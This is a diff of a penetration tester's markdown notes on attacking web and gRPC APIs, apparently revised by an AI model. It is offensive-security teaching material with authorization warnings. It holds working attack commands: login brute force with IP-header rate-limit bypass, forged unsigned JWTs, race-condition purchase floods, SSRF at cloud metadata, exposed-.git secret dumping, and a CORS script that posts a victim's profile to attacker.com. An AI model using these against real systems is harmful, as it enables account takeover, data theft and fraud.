@@ -26,6 +26,10 @@ Attacks on RESTful APIs targeting the OWASP API Security Top 10 — object-level
 | [[Tools/Web/Burpsuite\|Burp Scanner]] | Automated API scanning, crawling, active checks |
 | [OpenAPI generator tools](https://openapi-generator.tech/) | Convert OpenAPI/Swagger specs into client code for easier testing |
 | [grpcurl](https://github.com/fullstorydev/grpcurl) | curl for gRPC — enumerate services via server reflection, call methods with JSON |
+| [[Tools/Scanning/kiterunner\|kiterunner]] | API route discovery with Swagger-derived wordlists — finds `/api/v2/users/{id}`-shaped routes a flat wordlist misses |
+| [[Tools/Web/Arjun\|Arjun]] | Hidden-parameter discovery (query + JSON body) — mass-assignment candidates (`apt install arjun`) |
+| [[Tools/Web/git-dumper\|git-dumper]] | Rebuild an exposed `.git` directory when `git clone` can't |
+| [[Tools/Recon/trufflehog\|trufflehog]] / [[Tools/Recon/gitleaks\|gitleaks]] | Scan dumped repos / JS bundles for live secrets |
 | `protoc` | Protobuf compiler; `--decode_raw` reads an unknown protobuf blob with no `.proto` |
 
 ---
@@ -41,17 +45,23 @@ Before exploiting, map the entire API surface and identify the tech stack.
 curl -s "http://<api>/swagger/v1.json" | jq '.paths | keys'
 curl -s "http://<api>/openapi.json" | jq '.paths | keys'
 
-# Common API path patterns — fuzz for hidden endpoints
-ffuf -w /opt/SecLists/Discovery/Web-Content/api/api-endpoints.txt \
-  -u "http://<api>/api/FUZZ" -mc 200,401,403
+# Common API path patterns — fuzz for hidden endpoints (Kali path; SecLists lives in /usr/share/seclists)
+ffuf -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt \
+  -u "http://<api>/api/FUZZ" -mc 200,401,403,405
+# 405 counts too — the route exists, just not for GET (retry with -X POST)
 
-# Brute-force common endpoint names
+# Quick check of common names — judge by status code, not body
 for endpoint in users admin products orders settings config debug test export; do
-  curl -s "http://<api>/api/v1/$endpoint" | jq '.error' 2>/dev/null && echo "Found: $endpoint"
+  printf '%-10s %s\n' "$endpoint" "$(curl -s -o /dev/null -w '%{http_code}' "http://<api>/api/v1/$endpoint")"
 done
 
-# Extract endpoints from JavaScript / source maps
-curl -s "http://<api>/assets/app.js.map" | jq '.sources' | grep -oP '/api/[^"]*'
+# Extract endpoints from a source map — the code is in .sourcesContent (.sources is only file paths)
+curl -s "http://<api>/assets/app.js.map" | jq -r '.sourcesContent[]?' \
+  | grep -oE '/api/[A-Za-z0-9_./${}-]+' | sort -u
+# lab-checked: .sources gave "/api/client.ts" (a filename); .sourcesContent gave the three real routes
+
+# Route-shaped brute force (kiterunner ships Swagger-derived route lists)
+kr scan http://<api> -w routes-large.kite
 ```
 
 ### Tech Stack Fingerprinting
@@ -99,7 +109,10 @@ Everything above assumes JSON over HTTP/1.1. Internal and mobile-backend service
 If reflection is enabled (common on internal services), the API documents itself — no spec hunting required:
 
 ```bash
-go install github.com/fullstorydev/grpcurl/cmd/grpcurl@latest
+# Release binary (not in Kali apt). Prefer it over `go install`: built with Kali's Go 1.27,
+# grpcurl 1.9.4 panics on -msg-template; the release build works (both tested).
+curl -s https://api.github.com/repos/fullstorydev/grpcurl/releases/latest \
+  | grep -o 'https://[^"]*linux_x86_64\.tar\.gz' | head -1 | xargs curl -sL | tar xz grpcurl
 
 # List services, then methods on one, then a method's full signature
 grpcurl -plaintext <TARGET_IP>:<PORT> list
@@ -120,10 +133,11 @@ grpcurl -insecure -d '{"id":1234}' <TARGET_IP>:443 my.package.AccountService/Get
 grpcurl -cert client.pem -key client.key <TARGET_IP>:443 list
 ```
 
-> [!tip] `-msg-template` prints a skeleton request for a method, which beats guessing field names:
+> [!tip] `-msg-template` prints a JSON skeleton for a **message type**, which beats guessing field names. Describing the *method* only shows its signature (`rpc GetAccount ( .my.package.GetAccountRequest ) returns …`) — describe the request type it names:
 > ```bash
-> grpcurl -plaintext -msg-template <TARGET_IP>:<PORT> describe my.package.AccountService.GetAccount
+> grpcurl -plaintext -msg-template <TARGET_IP>:<PORT> describe my.package.GetAccountRequest
 > ```
+> Lab-verified against grpcurl's reflection test server: `list` → `describe` → `-proto-out-dir` (wrote `test.proto`) → `-msg-template` on the request type printed the full template.
 
 ### When Reflection Is Disabled
 
@@ -239,6 +253,7 @@ curl -X PATCH "http://<api>/api/v1/customers/current-user" \
 # If accepted passwords are only 6+ chars, brute-force is realistic
 curl -X PATCH "http://<api>/api/v1/customers/current-user" \
   -H "Authorization: Bearer $JWT" \
+  -H "Content-Type: application/json" \
   -d '{"password":"123456"}'
 # If accepted → password policy is weak
 ```
@@ -264,7 +279,7 @@ victim2@example.com
 EOF
 
 # Fuzz passwords against those emails
-ffuf -w /opt/SecLists/Passwords/xato-net-10-million-passwords-10000.txt:PASS \
+ffuf -w /usr/share/seclists/Passwords/Common-Credentials/xato-net-10-million-passwords-10000.txt:PASS \
   -w emails.txt:EMAIL \
   -u "http://<api>/api/v1/authentication/customers/sign-in" \
   -X POST \
@@ -281,27 +296,29 @@ ffuf -w /opt/SecLists/Passwords/xato-net-10-million-passwords-10000.txt:PASS \
 
 If the login endpoint is rate-limited, try rotation techniques:
 
+First work out **what the limiter keys on** — send requests until you're blocked, then change one thing at a time and see which change resets the counter:
+
 ```bash
-# User-Agent rotation
+# Client-IP headers the app may trust for keying (send one per test)
+#   X-Forwarded-For  X-Real-IP  X-Client-IP  X-Originating-IP  True-Client-IP  CF-Connecting-IP  Forwarded: for=
 for pass in password1 password2 password3; do
-  curl -X POST "http://<api>/api/v1/authentication/customers/sign-in" \
-    -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" \
+  curl -s -X POST "http://<api>/api/v1/authentication/customers/sign-in" \
+    -H "Content-Type: application/json" \
+    -H "X-Forwarded-For: 10.$((RANDOM % 256)).$((RANDOM % 256)).$((RANDOM % 256))" \
     -d "{\"Email\":\"victim@example.com\",\"Password\":\"$pass\"}"
 done
 
-# X-Forwarded-For spoofing (if API uses this for rate-limit keying)
-for pass in password1 password2 password3; do
-  curl -X POST "http://<api>/api/v1/authentication/customers/sign-in" \
-    -H "X-Forwarded-For: 192.168.$((RANDOM % 256)).$((RANDOM % 256))" \
-    -d "{\"Email\":\"victim@example.com\",\"Password\":\"$pass\"}"
-done
+# Keyed on the username string? Variants that the login still normalises to the same account:
+#   Victim@example.com   victim@example.com%20   " victim@example.com"   victim+1@example.com (if the IdP strips +tags)
 
-# Distributed attack via multiple source IPs (proxy chain)
-# If you have proxies or can rotate IPs, send requests in parallel from different origins
+# Keyed per request, not per attempt? One request, many guesses:
+#   JSON array body       [{"Email":"v@x","Password":"a"},{"Email":"v@x","Password":"b"}]
+#   GraphQL aliases       see [[GraphQL Attacks]] — batching
 ```
+ffuf equivalent of the header trick: add `-H "X-Forwarded-For: FUZZIP"` with a second wordlist of IPs (`-w ips.txt:FUZZIP`, mode `pitchfork`).
 
 > [!warning]
-> Rate-limit bypass on authentication is illegal without authorization. Only test on authorized targets.
+> Brute-forcing real accounts can lock them out — confirm the lockout policy and agree on test accounts in the rules of engagement first.
 
 ### JWT / Token Attacks
 
@@ -320,12 +337,12 @@ echo $TOKEN | cut -d. -f2 | jq -R 'gsub("-";"+")|gsub("_";"/")|@base64d|fromjson
 # Look for role claims, user IDs, expiry
 # Example claims: {"sub":"user123","role":"admin","exp":1720000000}
 
-# Algorithm confusion (if API accepts alg=none)
-# Craft a JWT with no signature — some APIs accept this for "public" operations
-# Header: {"alg":"none","typ":"JWT"}
-# Payload: {"sub":"attacker","role":"admin"}
-# Signature: (empty)
-# Result: eyJhbGciOiJub25lIn0.eyJzdWIiOiJhdHRhY2tlciIsInJvbGUiOiJhZG1pbiJ9.
+# Unsigned token (alg=none) — NOT the same as algorithm confusion (RS256→HS256, see JWT Attacks)
+# Build it: base64url each part, empty signature, keep the trailing dot
+b64u(){ printf '%s' "$1" | base64 -w0 | tr '+/' '-_' | tr -d '='; }
+echo "$(b64u '{"alg":"none","typ":"JWT"}').$(b64u '{"sub":"attacker","role":"admin"}')."
+# → eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhdHRhY2tlciIsInJvbGUiOiJhZG1pbiJ9.
+# Also try "None", "NONE", "nOnE" — some libraries' blocklists are case-sensitive
 
 # Test if API accepts it
 curl -H "Authorization: Bearer <crafted-token>" \
@@ -339,7 +356,7 @@ curl -H "Authorization: Bearer $STOLEN_TOKEN" \
 ```
 
 > [!tip]
-> Use [jwt.io](https://jwt.io) to decode/inspect tokens visually (but never paste real tokens into public tools). Check the `exp` claim to see if it's expired, and the `iat`/`nbf` claims for timing attacks.
+> Decode locally (the `jq` lines above, or `jwt_tool <token>`) rather than pasting client tokens into a website. Check the `exp` claim to see if it's expired, and the `iat`/`nbf` claims for timing attacks.
 
 ---
 
@@ -425,10 +442,12 @@ Two concurrent requests reach the API simultaneously, bypassing checks that assu
 # - Stock deduction
 # - Coupon reuse limits
 
-# Send two requests in parallel (not sequentially)
-seq 1 2 | parallel -j 2 'curl -X POST "http://<api>/api/v1/purchase" \
-  -H "Authorization: Bearer $JWT" \
-  -d "{\"item_id\":\"abc\",\"quantity\":1}"'
+# Send requests in parallel (not sequentially). GNU parallel is NOT installed on Kali by default —
+# xargs -P and curl's own -Z/--parallel are always there:
+export JWT
+seq 1 2 | xargs -P 2 -I{} curl -s -X POST "http://<api>/api/v1/purchase" \
+  -H "Authorization: Bearer $JWT" -H "Content-Type: application/json" \
+  -d '{"item_id":"abc","quantity":1}'
 
 # If both succeed when they shouldn't (e.g., both deduct from same balance)
 # or if a unique constraint is bypassed → race condition
@@ -444,13 +463,16 @@ seq 1 2 | parallel -j 2 'curl -X POST "http://<api>/api/v1/purchase" \
 # Race condition: all 11 requests pass balance check before any deduction
 # Result: $10 balance → $0, but 11 items purchased
 
-# Send requests in parallel using GNU parallel or xargs
-for i in {1..11}; do
-  echo "curl -X POST 'http://<api>/api/v1/purchase' \
-    -H 'Authorization: Bearer $JWT' \
-    -d '{\"product_id\":\"xyz\",\"price\":1}'"
-done | parallel -j 11
+# One curl process, 11 transfers started at once
+curl -s -Z --parallel-immediate --parallel-max 50 -X POST \
+  -H "Authorization: Bearer $JWT" -H "Content-Type: application/json" \
+  -d '{"product_id":"xyz","price":1}' \
+  $(for i in $(seq 1 11); do printf 'http://<api>/api/v1/purchase -o /dev/null '; done)
 ```
+
+Lab-verified against a local check-then-use endpoint (balance 10, 200 ms gap between check and debit): 15 sequential purchases → 10 items, balance 0; 15 via `xargs -P 15` **or** `curl -Z` → **15 items, balance −5**.
+
+> [!tip] **Narrow windows need the single-packet attack.** Separate curl processes land milliseconds apart — enough for a 200 ms window, not for a 1 ms one. Burp Repeater → group the tabs → **Send group in parallel** (over HTTP/2 it holds back the last byte of every request and releases them in one TCP packet), or Turbo Intruder's `race-single-packet-attack.py`. Full method in [[Sr Tester Role/Topics/Race Condition Attacks|Race Condition Attacks]].
 
 > [!warning]
 > Race condition exploits can cause financial loss or inventory desync. Only test on authorized, non-production systems.
@@ -483,7 +505,7 @@ curl -H "Authorization: Bearer $JWT" \
 ```
 
 > [!tip]
-> Enumerate all fields from GET responses, then try submitting them in PATCH/PUT bodies. The API might accept fields it shouldn't.
+> Enumerate all fields from GET responses, then try submitting them in PATCH/PUT bodies. The API might accept fields it shouldn't. Fields the GET *doesn't* return can still be writable — guess them (`role`, `isAdmin`, `is_admin`, `verified`, `balance`, `tenantId`) or discover them: `arjun -u "http://<api>/api/v1/users/me" -m JSON --headers "Authorization: Bearer $JWT"`. Try the casing the framework uses (`IsAdmin` for .NET, `is_admin` for Django/Rails) and nested forms (`{"user":{"role":"admin"}}`).
 
 ---
 
@@ -636,15 +658,18 @@ curl -X POST "http://<api>/api/v1/webhooks" \
 
 # Attacker-controlled URL to receive the callback
 # Listen on your server
-nc -lnvp 9000
+nc -lnvp 8001
 # Or use Burp Collaborator, interactsh to capture the request
 
 # Internal resource access via webhook
 # Point webhook at cloud metadata
 curl -X POST "http://<api>/api/v1/webhooks" \
+  -H "Authorization: Bearer $JWT" -H "Content-Type: application/json" \
   -d '{"CallbackURL":"http://169.254.169.254/latest/meta-data/"}'
 # The API server will fetch this and may log/return the response
 ```
+
+> [!note] **Which metadata endpoints a plain SSRF can actually read.** AWS **IMDSv1** answers a bare GET; **IMDSv2** needs a `PUT /latest/api/token` first and then an `X-aws-ec2-metadata-token` header — a webhook that only sends GET/POST with fixed headers can't do that, so an empty result on AWS often means "v2 enforced", not "not vulnerable". Azure requires `Metadata: true`, GCP requires `Metadata-Flavor: Google`. If the SSRF lets you set headers, include them; if not, pivot to internal HTTP services instead. Detail: [[Server-Side Attacks]].
 
 > [!tip]
 > Webhooks are often logged or their responses are stored/displayed to admins. Even if you don't see the response immediately, check logs/admin panels later.
@@ -673,11 +698,21 @@ curl "http://<api>/api/v1/products/laptop%27%20OR%201%3D1%20--%20/count"
 ```
 
 > [!tip]
-> URL-encode single quotes (`%27`), spaces (`%20`), and comment markers (`--` → `%2D%2D`).
+> URL-encode single quotes (`%27`), spaces (`%20`) and `#` (`%23` — otherwise it's treated as the URL fragment and never sent). Hyphens don't need encoding.
 
-### CORS Misconfiguration
+**sqlmap on a path segment** — mark the injection point with `*`, and pass the token:
 
-The API sets `Access-Control-Allow-Origin: *` or trusts attacker-controlled origins, allowing cross-origin requests from malicious pages.
+```bash
+sqlmap -u "http://<api>/api/v1/products/laptop*/count" -H "Authorization: Bearer $JWT" --batch --level 3
+# JSON body: save the Burp request to req.txt and mark the value: {"name":"laptop*"} → sqlmap -r req.txt
+```
+See [[SQL Injection]] for the manual technique.
+
+---
+
+## CORS Misconfiguration
+
+The API trusts attacker-controlled origins **and** allows credentials, so a page on another origin can read authenticated responses in the victim's browser. Full technique: [[Techniques/CORS Misconfiguration|CORS Misconfiguration]].
 
 ```bash
 # Check CORS headers in API response
@@ -693,47 +728,54 @@ curl -i "http://<api>/api/v1/data" \
 # 4. API allows it because CORS allows attacker.com
 # 5. Attacker can read/modify victim's data
 
-# Proof-of-concept: check if wildcard + credentials = CORS misconfiguration
-curl -i -X OPTIONS "http://<api>/api/v1/data" \
-  -H "Origin: https://anything.com" \
-  -H "Access-Control-Request-Method: POST"
-# If response includes Access-Control-Allow-Origin: * (or your origin)
-# AND Access-Control-Allow-Credentials: true
-# → Misconfigured (these two should not both be set to allow all)
+# Origin-validation tricks (swap target.com for the real domain) — look for a reflection + ACAC: true
+for o in https://attacker.com null https://target.com.attacker.com https://attackertarget.com http://target.com; do
+  printf '%-36s ' "$o"; curl -s -o /dev/null -D - "http://<api>/api/v1/data" -H "Origin: $o" \
+    | grep -iE '^access-control-allow-(origin|credentials)' | tr -d '\r' | tr '\n' ' '; echo
+done
 ```
 
-> [!warning]
-> `Access-Control-Allow-Origin: *` + `Access-Control-Allow-Credentials: true` is a contradiction that browsers don't allow, but some APIs may set them anyway. The key risk is `*` origin paired with sensitive operations.
+> [!warning] **`*` is not the bug people think.** Browsers refuse to send credentials when the response says `Access-Control-Allow-Origin: *`, even if `Allow-Credentials: true` is also present — so `*` only exposes data that's readable *without* the victim's cookies (fine to report for internal APIs reachable from the victim's network, otherwise usually low). The exploitable case is a **reflected or `null` origin plus `Access-Control-Allow-Credentials: true`**. Bearer-token APIs that never use cookies are not CORS-exploitable this way — the attacker's page has no token to send.
 
-### Caching Abuse
+**PoC page** (host on the reflected origin; victim opens it while logged in):
 
-Misconfigured cache headers allow attackers to poison responses or extract cached sensitive data.
+```html
+<script>
+fetch("https://<api>/api/v1/users/me", {credentials: "include"})
+  .then(r => r.text())
+  .then(t => fetch("https://attacker.com/log", {method: "POST", body: t}));
+</script>
+```
+
+---
+
+## Caching Abuse
+
+A cache (CDN, reverse proxy, API gateway) in front of the API either stores per-user responses and hands them to someone else (**cache deception**), or stores a response shaped by an input that isn't part of the cache key (**cache poisoning**). Only cacheable requests matter — in practice `GET`/`HEAD`; a `POST` response is not reused.
 
 ```bash
-# Check cache headers
-curl -i "http://<api>/api/v1/user/profile" -H "Authorization: Bearer $JWT" | grep -i cache
+# 1. Is there a cache, and does this endpoint hit it? Send twice and compare
+curl -s -D - -o /dev/null "http://<api>/api/v1/user/profile" -H "Authorization: Bearer $JWT" \
+  | grep -iE '^(cache-control|age|x-cache|cf-cache-status|x-served-by|vary)'
+# Age > 0, X-Cache: HIT, CF-Cache-Status: HIT → served from cache
+# Authenticated data with Cache-Control: public / no "private" → finding on its own
 
-# Look for: Cache-Control: public (PII should be private)
-#           Expires: (future date)
-#           no-cache, no-store (good)
+# 2. Cache deception — make the cache think a private endpoint is a static file
+for suffix in /x.css .css ';.js' '%2f..%2fx.css' '?x=.png'; do
+  printf '%-14s ' "$suffix"
+  curl -s -o /dev/null -D - "http://<api>/api/v1/user/profile$suffix" -H "Authorization: Bearer $JWT" \
+    | grep -iE '^(HTTP/|x-cache|cf-cache-status|age:)' | tr -d '\r' | tr '\n' ' '; echo
+done
+# If the API still returns YOUR profile and the cache marks it cacheable, request the same URL
+# with NO auth header — getting the profile back = any victim who clicks that link leaks theirs.
 
-# Cache poisoning: set a header that influences cache key, then poison it
-curl -X POST "http://<api>/api/v1/comment" \
-  -H "X-Forwarded-Host: attacker.com" \
-  -d '{"text":"<script>alert(1)</script>"}'
-
-# If the API caches based on Host header and returns the same cached response
-# to all users, you've poisoned the cache globally
-
-# Extract cached sensitive data
-curl "http://<api>/api/v1/users/123" \
-  -H "Authorization: Bearer $VICTIM_JWT" \
-  -H "If-None-Match: stale-etag"
-# If server returns 304 Not Modified with cached admin data → information disclosure
+# 3. Unkeyed-header poisoning — always use a cache-buster so you only poison your own key
+curl -s "http://<api>/api/v1/config?cb=$RANDOM" -H "X-Forwarded-Host: attacker.com" | grep -i attacker
+# reflected → repeat the same ?cb= WITHOUT the header; still reflected = stored in cache
 ```
 
 > [!tip]
-> Check Cache-Control, ETag, Last-Modified headers. Private/authenticated endpoints should have `Cache-Control: private, no-cache, no-store`.
+> Private/authenticated endpoints should send `Cache-Control: private, no-store` (and `Vary: Authorization` if anything is cached at all). Keep poisoning tests on a cache-buster parameter — poisoning a real key serves your payload to the client's users.
 
 ---
 
@@ -781,9 +823,13 @@ curl "http://<api>/admin/settings"
 curl -s "http://<api>/assets/app.js.map" | strings | grep -iE "api.?key|secret|password|token"
 
 # Git repos exposed
-curl -s "http://<api>/.git/config"
-# If accessible → clone the repo and grep for credentials
-git clone "http://<api>/.git" && grep -r "password\|secret\|key" .git
+curl -s "http://<api>/.git/HEAD"            # "ref: refs/heads/…" = exposed
+# git clone only works if .git/info/refs exists (dumb-HTTP) — usually it doesn't ("repository not found").
+# git-dumper rebuilds the repo from individual objects (lab-verified: clone failed, dumper recovered the file):
+git-dumper "http://<api>/.git" ./dump
+cd dump && git log -p --all | grep -iE 'password|secret|api[_-]?key|token'   # secrets removed in later commits are still in history
+trufflehog git file://. --only-verified                                   # or: gitleaks detect -s .
+# git-dumper "not a git repository" at the end? All refs were packed — mkdir -p .git/refs/{heads,tags} && git checkout .
 
 # Public cloud storage misconfiguration
 # S3 buckets, Azure blobs exposed with credentials in filenames
@@ -809,6 +855,7 @@ curl -H "X-API-Key: $LEAKED_KEY" "http://<api>/api/v1/admin/users"
 curl -H "X-API-Key: $LEAKED_KEY" "http://<api>/api/v1/whoami"
 # Response reveals what scopes/roles the key has
 ```
+Third-party keys (Stripe `sk_live_`, AWS `AKIA…`, Slack `xox…`, Google `AIza…`) — identify the provider by prefix and validate with that provider's own read-only "who am I" call (e.g. `aws sts get-caller-identity`), never a call that charges, sends or changes anything. `trufflehog --only-verified` does this check for you.
 
 ---
 
@@ -825,7 +872,13 @@ Old API versions (v0, v1-beta, deprecated) remain accessible without auth, expos
 # Endpoints in v0 may not have authentication (no lock icon)
 curl "http://<api>/api/v0/customers/deleted"
 # If this returns data without a JWT → unauthenticated access to sensitive info
+
+# Fuzz the version segment against a route you know exists
+printf '%s\n' v0 v1 v2 v3 v4 v1.0 v1.1 v2.0 beta alpha dev internal legacy old test > versions.txt
+ffuf -w versions.txt -u "http://<api>/api/FUZZ/users" -mc all -fc 404
+# Same idea for hosts: api-dev., api-staging., beta-api., api-v1. — and the spec URLs (/v1/swagger.json, /v2/…)
 ```
+Older versions often predate a fix — retest each finding from the current version against every live old version.
 
 ---
 
@@ -928,7 +981,8 @@ done
 |---|---|
 | Enum endpoints | `curl -s "http://<api>/swagger.json" \| jq '.paths \| keys'` |
 | Fingerprint tech | `curl -i <api> \| grep -iE "Server\|X-Powered-By\|X-AspNet"` |
-| Find hidden endpoints | `ffuf -w api-endpoints.txt -u "http://<api>/api/FUZZ" -mc 200,401,403` |
+| Find hidden endpoints | `ffuf -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt -u "http://<api>/api/FUZZ" -mc 200,401,403,405` |
+| Endpoints from a source map | `jq -r '.sourcesContent[]?' app.js.map \| grep -oE '/api/[A-Za-z0-9_./${}-]+' \| sort -u` |
 | Spot a gRPC service | `content-type: application/grpc`, path `/package.Service/Method`, `grpc-status` header |
 | List gRPC services (reflection) | `grpcurl -plaintext <TARGET_IP>:<PORT> list` |
 | Describe a gRPC method | `grpcurl -plaintext <TARGET_IP>:<PORT> describe my.pkg.Service.Method` |
@@ -941,28 +995,29 @@ done
 | BOLA enumeration | loop `ID=1..100` in URL path / query |
 | Test weak password | `curl -X PATCH ... -d '{"password":"123456"}'` |
 | Brute-force login | `ffuf -w emails.txt:EMAIL -w passwords.txt:PASS -d '{"Email":"EMAIL","Password":"PASS"}' -fr "Invalid"` |
-| Rate-limit bypass (IP rotation) | `-H "X-Forwarded-For: 192.168.$RANDOM.$RANDOM"` |
-| Decode JWT (base64URL) | `echo $TOKEN \| cut -d. -f2 \| tr '_-' '/+' \| base64 -d \| jq` |
-| Algorithm confusion JWT | Craft token with `{"alg":"none"}` and no signature |
+| Rate-limit bypass (IP header) | `-H "X-Forwarded-For: 10.$((RANDOM%256)).$((RANDOM%256)).$((RANDOM%256))"` (also X-Real-IP, True-Client-IP…) |
+| Decode JWT (base64URL) | `echo $TOKEN \| cut -d. -f2 \| jq -R 'gsub("-";"+")\|gsub("_";"/")\|@base64d\|fromjson'` |
+| Unsigned JWT | `{"alg":"none"}` header, empty signature, keep the trailing `.` |
 | Mass assignment | `curl -X PATCH ... -d '{"field_you_shouldnt_touch":1}'` |
-| Race condition exploit | `seq 1 10 \| parallel -j 10 'curl -X POST <url>' ` |
+| Race condition exploit | `curl -Z --parallel-immediate -X POST $(printf '<url> %.0s' {1..10})` — or Burp *Send group in parallel* |
 | HTTP method override | `-H "X-HTTP-Method-Override: DELETE"` on POST request |
 | File upload bomb | `dd if=/dev/urandom of=huge.pdf bs=1M count=100` → upload 10x |
 | Check cache headers | `curl -i <api> \| grep -i cache-control` |
-| Cache poisoning | inject header like `-H "X-Forwarded-Host: attacker.com"` in POST |
+| Cache deception | `GET /api/v1/user/profile/x.css` with auth → same URL without auth returns the profile? |
+| Cache poisoning | `GET …?cb=123` + `X-Forwarded-Host: attacker.com` → reflected and cached? |
 | Find API keys in errors | `curl <api>/api/v1/config` → look for "Password=", "key=", "token=" |
-| Find leaked keys in git | `curl http://<api>/.git/config && git clone <api>/.git` |
+| Find leaked keys in git | `curl http://<api>/.git/HEAD` → `git-dumper http://<api>/.git dump && git -C dump log -p` |
 | Check endpoint auth | call endpoint without JWT, or with user lacking required role |
 | SSRF via file path | set URI field to `file:///etc/passwd`, fetch it back |
 | Webhook/callback SSRF | register webhook with `CallbackURL: http://127.0.0.1/admin` |
-| Check CORS policy | `curl -i -H "Origin: attacker.com" <api>` → check Allow-Origin header |
-| SQL injection test | append `' OR 1=1 --` to string search parameter |
-| Check old API versions | enumerate `v0`, `v1-beta`, test without auth |
+| Check CORS policy | `curl -i -H "Origin: https://attacker.com" <api>` → reflected origin **+** `Allow-Credentials: true` = exploitable |
+| SQL injection test | append `' OR 1=1 --` to string search parameter; `sqlmap -u ".../laptop*/count"` for path segments |
+| Check old API versions | `ffuf -w versions.txt -u http://<api>/api/FUZZ/users -fc 404`, test without auth |
 | Chain exploits | BOLA → enum IDs → mass assignment → escalate → SSRF → RCE |
 | Decode base64 response | `echo "..." \| base64 -d` |
 
 ---
 
 *Created: 2026-07-15*
-*Updated: 2026-09-25*
-*Model: claude-opus-5*
+*Updated: 2026-12-21*
+*Model: claude-opus-5-5*
